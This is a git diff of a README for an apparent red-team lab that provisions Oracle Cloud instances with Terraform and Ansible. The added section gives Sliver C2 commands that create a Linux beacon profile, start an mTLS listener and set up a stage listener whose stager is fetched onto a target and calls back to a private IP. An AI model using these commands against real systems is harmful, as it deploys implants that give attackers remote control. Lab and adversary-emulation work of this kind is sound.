@@ -31,7 +31,59 @@ Generate SSH keypair to access the OCI compute instances and resources:
 ssh-keygen -t RSA -b 4096 -f ~/.ssh/oci_key
 ```
 
-## Deployment Instructions
+
+### Default Login
+
+Once the OCI instance has been fully deployed and provisioned, attempt to SSH into it with the default username: `opc`, like so:
+```go
+ssh -i ~/.ssh/oci_key opc@COMPUTE_INSTANCE_IP
+```
+
+## Ansible 
+
+### Tips
+- Install [`prettier`](https://prettier.io/) to auto format your Ansible playbooks. This will ensure your playbooks are syntatically correct and save you a TON of headaches!
+-  DigitalOcean has a thorough Ansible tutorial series that with some helpful commands that can assist you in trouble shooting, configuration management etc:  [How To Manage Remote Servers with Ansible](https://www.digitalocean.com/community/tutorial-series/how-to-manage-remote-servers-with-ansible)
+
+
+Test Ansible playbook
+```go
+ansible-playbook get_stager.yml --ask-become-pass
+```
+
+## Execution Workflow
+
+### 1) Sliver C2
+
+**1) Create the profile**
+
+The following command creates a new profile that we will use for our stage listener. When the stager is executed on the target it will call back to the stage listener and will form the beacon based on the below profile:   
+```go
+profiles new --mtls 10.40.66.242 --arch arm64 --os linux --format elf anxiety-prone-gator
+```
+List the profile(s) you just created
+```go
+profiles
+```
+
+Start the mtls listener to catch the eventual connection request from the implant
+```go
+mtls
+```
+
+List the jobs:
+```go
+jobs
+```
+
+**2) Stage Listener.**
+
+Create stager listener and map to the profile `anxiety-prone-gator`. Once it receives the request from the stager/payload, it will send the beacon through that connection. The stage listener knows which beacon to send because it is attached to the beacon profile [[#profiles command]]. The below will generate a random name for the stager. Grab that stager from the target machine.
+```go
+stage-listener --url http://10.40.66.242:5555 --profile anxiety-prone-gator
+```
+
+### Terraform Deployment Instructions
 
 1. Clone the repository and change into the directory
 
@@ -55,43 +107,6 @@ terraform plan
 ```go
 terraform apply --auto-approve
 ```
-
-### Default Login
-
-Once the OCI instance has been fully deployed and provisioned, attempt to SSH into it with the default username: `opc`, like so:
-```go
-ssh -i ~/.ssh/oci_key opc@COMPUTE_INSTANCE_IP
-```
-
-## Ansible 
-
-*Hint:* Install [`prettier`](https://prettier.io/) to auto format your Ansible playbooks. This will ensure your playbooks are syntatically correct and save you a TON of headaches!
-
-DigitalOcean has a thorough Ansible tutorial series that with some helpful commands that can assist you in trouble shooting, configuration management etc:  [How To Manage Remote Servers with Ansible](https://www.digitalocean.com/community/tutorial-series/how-to-manage-remote-servers-with-ansible)
-
-
-Test Ansible playbook
-```go
-ansible-playbook get_stager.yml --ask-become-pass
-```
-
-
-## Sliver C2
-
-Tutorial Series: **[Sliver.sh](https://sliver.sh/)**
-
-Sliver C2 is an open-source command and control (C2) framework developed by BishopFox. It is designed for adversary emulation, red teaming, and penetration testing. Sliver provides features similar to other C2 frameworks like Cobalt Strike and Metasploit, but it is particularly popular for its flexibility, modularity, and support for multiple operating systems.
-
-### **Key Features of Sliver C2:**
-- **Cross-platform Support:** Works on Windows, Linux, and macOS.
-- **Multiple Communication Channels:** Uses HTTP, HTTPS, DNS, and Mutual TLS (mTLS) for covert communication.
-- **Built-in Payload Generation:** Allows easy deployment of implants (beacons) in various formats.
-- **Multi-user Support:** Supports team-based operations.
-- **Dynamic Evasion Techniques:** Includes features to bypass endpoint detection and response (EDR) solutions.
-- **Extensibility:** Can be customized with Golang for additional functionalities.
-
-
-
 
 ## Troubleshooting Tips
 
